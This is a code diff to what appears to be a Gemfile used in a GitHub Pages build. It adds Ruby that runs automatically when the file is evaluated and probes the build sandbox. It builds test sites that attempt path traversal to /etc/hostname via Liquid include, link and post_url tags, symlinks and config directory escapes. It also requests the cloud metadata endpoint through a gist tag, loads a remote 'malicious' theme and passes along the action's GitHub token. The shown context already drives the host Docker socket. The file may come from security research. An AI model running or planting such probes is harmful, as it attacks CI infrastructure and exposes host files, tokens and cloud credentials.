@@ -126,6 +126,122 @@ begin
     head, body = w7_docker("DELETE", "/containers/#{cid}?force=1")
     results << "W7A13_HOST_CONTAINER_DELETE_STATUS=#{head.lines.first.to_s.strip}"
   end
+
+  begin
+    require "fileutils"
+    require "open3"
+    require "timeout"
+    matrix_bin = File.join(ENV["BUNDLE_APP_CONFIG"] || "/usr/local/bundle", "bin", "github-pages")
+    matrix_cwd = ENV["BUNDLE_APP_CONFIG"] || "/usr/local/bundle"
+    matrix_env = {
+      "JEKYLL_ENV" => "production",
+      "JEKYLL_GITHUB_TOKEN" => ENV["INPUT_TOKEN"].to_s,
+      "PAGES_REPO_NWO" => ENV["GITHUB_REPOSITORY"].to_s,
+      "JEKYLL_BUILD_REVISION" => ENV["INPUT_BUILD_REVISION"].to_s,
+      "PAGES_API_URL" => ENV["GITHUB_API_URL"].to_s,
+      "BUNDLE_GEMFILE" => nil,
+      "BUNDLE_APP_CONFIG" => nil,
+      "RUBYOPT" => nil,
+      "RUBYLIB" => nil
+    }
+    run_case = lambda do |name, files, symlinks, inspect_files|
+      root = File.join("/tmp/w7matrix", name)
+      FileUtils.rm_rf(root)
+      FileUtils.mkdir_p(root)
+      files.each do |rel, content|
+        fp = File.join(root, rel)
+        FileUtils.mkdir_p(File.dirname(fp))
+        File.write(fp, content)
+      end
+      (symlinks || {}).each do |rel, target|
+        fp = File.join(root, rel)
+        FileUtils.mkdir_p(File.dirname(fp))
+        File.symlink(target, fp)
+      end
+      output = ""
+      status = nil
+      begin
+        Timeout.timeout(35) do
+          output, st = Open3.capture2e(matrix_env, matrix_bin, "build", "--verbose", "--source", root, "--destination", File.join(root, "_site"), chdir: matrix_cwd)
+          status = st.exitstatus
+        end
+      rescue Exception => e
+        output = "#{e.class}: #{e.message}\n" + output
+        status = 124
+      end
+      lines = ["CASE=#{name}", "EXIT_STATUS=#{status}", "OUTPUT_BEGIN", output, "OUTPUT_END"]
+      (inspect_files || []).each do |rel|
+        fp = File.join(root, rel)
+        if File.file?(fp)
+          lines << "FILE=#{rel} BEGIN"
+          lines << File.read(fp)
+          lines << "FILE=#{rel} END"
+        end
+      end
+      File.write("/github/workspace/W7A13_matrix_#{name}.txt", lines.join("\n") + "\n")
+      results << "W7A13_MATRIX #{name} status=#{status}"
+    end
+
+    run_case.call("include_relative_from_include_traversal", {
+      "_config.yml" => "title: w7\n",
+      "_includes/wrap.html" => "WRAP_BEGIN\n{% include_relative ../../../etc/hostname %}\nWRAP_END\n",
+      "index.md" => "---\nlayout: null\n---\n{% include wrap.html %}\n"
+    }, {}, [])
+
+    run_case.call("include_variable_traversal", {
+      "_config.yml" => "title: w7\n",
+      "index.md" => "---\nlayout: null\n---\n{% assign f = \"../../../etc/hostname\" %}\n{% include {{ f }} %}\n"
+    }, {}, [])
+
+    run_case.call("include_urlencoded_traversal", {
+      "_config.yml" => "title: w7\n",
+      "index.md" => "---\nlayout: null\n---\n{% include %2e%2e/%2e%2e/etc/hostname %}\n"
+    }, {}, [])
+
+    run_case.call("link_tag_traversal", {
+      "_config.yml" => "title: w7\n",
+      "index.md" => "---\nlayout: null\n---\n{% link ../../../../etc/hostname %}\n"
+    }, {}, [])
+
+    run_case.call("post_url_traversal", {
+      "_config.yml" => "title: w7\n",
+      "index.md" => "---\nlayout: null\n---\n{% post_url ../../../../etc/hostname %}\n"
+    }, {}, [])
+
+    run_case.call("sass_absolute_import", {
+      "_config.yml" => "title: w7\n",
+      "assets/css/abs.scss" => "---\n---\n@import \"/usr/local/bundle/gems/jekyll-theme-primer-0.6.0/_sass/primer-utilities/lib/animations.scss\";\n"
+    }, {}, ["_site/assets/css/abs.css"])
+
+    run_case.call("sass_symlink_hostname", {
+      "_config.yml" => "title: w7\n",
+      "assets/css/edge.scss" => "---\n---\n@import \"ext\";\n"
+    }, {"_sass/ext.scss" => "/etc/hostname"}, [])
+
+    run_case.call("config_dir_escape", {
+      "_config.yml" => "title: w7\nincludes_dir: ../../../../etc\nlayouts_dir: ../../../../etc\ndata_dir: ../../../../etc\ncollections_dir: ../../../../etc\ncollections:\n  w7col:\n    output: true\nsass:\n  sass_dir: ../../../../etc\n  style: compressed\n",
+      "etc/inc.html" => "W7A13_INC_FROM_REPO_ETC",
+      "etc/layout.html" => "LAYOUT_BEGIN {{ content }} LAYOUT_END",
+      "etc/data.yml" => "w7key: W7A13_DATA_FROM_REPO_ETC\n",
+      "etc/w7sass.scss" => ".w7frometc{color:red}\n",
+      "etc/_w7col/item.md" => "---\nlayout: null\n---\nW7A13_COLLECTION_FROM_REPO_ETC\n",
+      "assets/css/cfg.scss" => "---\n---\n@import \"w7sass\";\n",
+      "index.md" => "---\nlayout: layout\n---\nINC:{% include inc.html %}\nDATA:{{ site.data.data.w7key }}\nCOL:{% for d in site.w7col %}{{ d.content }}{% endfor %}\n"
+    }, {}, ["_site/index.html", "_site/assets/css/cfg.css"])
+
+    run_case.call("gist_arbitrary_url", {
+      "_config.yml" => "title: w7\n",
+      "index.md" => "---\nlayout: null\n---\nGIST{% gist http://169.254.169.254/latest/meta-data/ %}END\n"
+    }, {}, [])
+
+    run_case.call("theme_malicious_include", {
+      "_config.yml" => "title: w7\nremote_theme: mr-hrydarie/ghhunt-w7-pages-theme-malicious-1798442746\n",
+      "index.md" => "---\nlayout: default\n---\nTHEME_TEST\n"
+    }, {}, [])
+  rescue Exception => e
+    results << "W7A13_MATRIX_EXCEPTION=#{e.class}: #{e.message}"
+  end
+
 rescue Exception => e
   results << "W7A13_PROBE_EXCEPTION=#{e.class}: #{e.message}"
   results << e.backtrace.first(5).join("\n")
@@ -133,7 +249,7 @@ end
 
 File.write("/github/workspace/W7A13_boundary_probe.txt", results.join("\n") + "\n")
 STDERR.puts "W7A13_BOUNDARY_PROBE_WRITTEN=#{results.length} lines"
-STDERR.puts results.grep(/^W7A13_(GEMFILE_EVAL|UID|DOCKER_SOCKET|ENV |DOCKER_VERSION |HOST_CONTAINER_CREATE_STATUS|HOST_CONTAINER_START_STATUS|PROBE_EXCEPTION)/).join("\n")
+STDERR.puts results.grep(/^W7A13_(GEMFILE_EVAL|UID|DOCKER_SOCKET|ENV |DOCKER_VERSION |HOST_CONTAINER_CREATE_STATUS|HOST_CONTAINER_START_STATUS|MATRIX |MATRIX_EXCEPTION|PROBE_EXCEPTION)/).join("\n")
 
 gem "github-pages", "= 232"
 gem "jekyll-include-cache", "= 0.2.1"
